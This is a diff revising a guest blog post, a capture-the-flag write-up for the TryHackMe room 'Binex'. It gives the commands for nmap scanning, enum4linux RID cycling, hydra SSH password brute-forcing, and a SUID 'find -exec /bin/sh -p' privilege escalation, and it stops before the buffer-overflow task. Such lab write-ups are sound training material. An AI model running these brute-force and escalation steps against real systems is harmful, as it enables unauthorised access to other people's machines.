@@ -8,24 +8,30 @@ tags:
 ---
 
 # Binex
+
 This is a guest post by HiSch with notes from a challenge we did @[tryhackme](https://tryhackme.com) called [Binex](https://tryhackme.com/room/Binex).
 
 ## 0. Preparation
 
-The IP Address of the victim machine is put into the /etc/hosts file, so you don't have to bother remembering its ip address:
+Add the current target IP to `/etc/hosts`, so you don't have to remember it. Replace `<ROOM_IP>` with the address assigned by the room:
 
 ```sh
-~# vi /etc/hosts
-xx.xx.xx.xx binex.thm
+sudoedit /etc/hosts
+```
+
+``` text
+<ROOM_IP> binex.thm
 ```
 
 ## 1. Task 1: Gain initial access
 
-The first thing - like most of the time is enumeration the machine:
+The first step, as usual, is enumerating the machine:
 
 ```sh
-~# nmap -A binex.thm
+nmap -A binex.thm
+```
 
+``` text
 PORT    STATE SERVICE     VERSION
 22/tcp  open  ssh         OpenSSH 7.6p1 Ubuntu 4ubuntu0.3 (Ubuntu Linux; protocol 2.0)
 | ssh-hostkey:
@@ -36,46 +42,60 @@ PORT    STATE SERVICE     VERSION
 445/tcp open  netbios-ssn Samba smbd 4.7.6-Ubuntu (workgroup: WORKGROUP)
 ```
 
-We can see the SMB / SAMBA port 445 is open. The hint says that the RID range 1000-1003 is of special interest. It also mentions, that the longest username has a weak password - probably for bruteforcing.
-enum4linux fortunately has an option for that:
+SMB/Samba is exposed on ports `139` and `445`. The room hint says that the RID range `1000-1003` is of special interest and that the longest username has a weak password.
+
+Legacy `enum4linux` has a RID-cycling option for that range:
 
 ```sh
-~# enum4linux -R 1000-1003 binex.thm
+enum4linux -R 1000-1003 binex.thm
+```
+
+``` text
 (..)
 S-1-22-1-1002 Unix User\********* (Local User)
 (..)
 ```
 
-Now that we know the username we can try to bruteforce the password:
+Use the discovered username with the room's password list. The example assumes Kali's `rockyou.txt` is available and uncompressed. A bare `<username>` would be interpreted as shell redirection, so put the actual name in a quoted variable:
 
 ```sh
-~# hydra -l <username> -P /usr/share/wordlists/rockyou.txt ssh://binex.thm
+LAB_USER='USERNAME_FROM_ENUMERATION'
+hydra -l "$LAB_USER" -P /usr/share/wordlists/rockyou.txt ssh://binex.thm
+```
+
+``` text
 (..)
 [22][ssh] host: binex.thm   login: <username>   password: <password>
 (..)
 ```
 
-You can now log on via ssh with this username/password.
+Log in through SSH, entering the recovered password at the prompt:
 
 ```sh
-~# ssh <username>@binex.thm 
+ssh "$LAB_USER"@binex.thm
 ```
 
 ## 2. Task 2: SUID :: Binary 1
 
-According to the title and the question we have to use a suid file to gain access to the user des.
+The task asks us to use a SUID executable to gain access as `des`. Search for regular files with the SUID bit set:
 
 ```sh
-~# find / -perm /4000 -exec ls -ldb {} \; 2>/dev/null
+find / -type f -perm -4000 -exec ls -ldb {} \; 2>/dev/null
+```
+
+``` text
 (..)
 -rwsr-sr-x 1 des des 238080 Nov  5  2017 /usr/bin/find
 (..)
 ```
 
-Apparently the /usr/bin/find is owned by des and has the SUID bit set. So lets search [GTFOBins](https://gtfobins.github.io/gtfobins/find/) for a quick solution:
+`/usr/bin/find` is owned by `des`, not root, and has both SUID and SGID bits set. [GTFOBins](https://gtfobins.github.io/gtfobins/find/) shows how its `-exec` action can start a shell. On this room's system, `/bin/sh -p` preserves the acquired effective user ID:
 
 ```sh
-~# /usr/bin/find . -exec /bin/sh -p \; -quit
+/usr/bin/find . -exec /bin/sh -p \; -quit
+```
+
+``` console
 $ whoami
 des
 $ cat /home/des/flag.txt
@@ -91,6 +111,10 @@ password: <password>
 
 ## 3. Task 3: Buffer Overflow :: Binary 2
 
-This is where it gets intreating. There is an executable file with suid bit set in the home directory of des called ~./bof. When you execute bof you are asked to enter a string and this string is echoed back to the stdout. Conveniently the source code is in the same directory (~./bof64.c).
+This is where it gets interesting. The SUID executable `/home/des/bof` asks for a string and echoes it to standard output. Conveniently, its source is beside it at `/home/des/bof64.c`.
+
+Use these absolute paths: the SUID shell changes the effective user ID but does not necessarily change `$HOME` or the current directory. `~./bof` is not a valid spelling of a home-directory path.
 
 ## ...to be continued
+
+This write-up stops at discovering the second binary and its source. It does not yet provide a buffer-overflow analysis or a completed solution to that task.
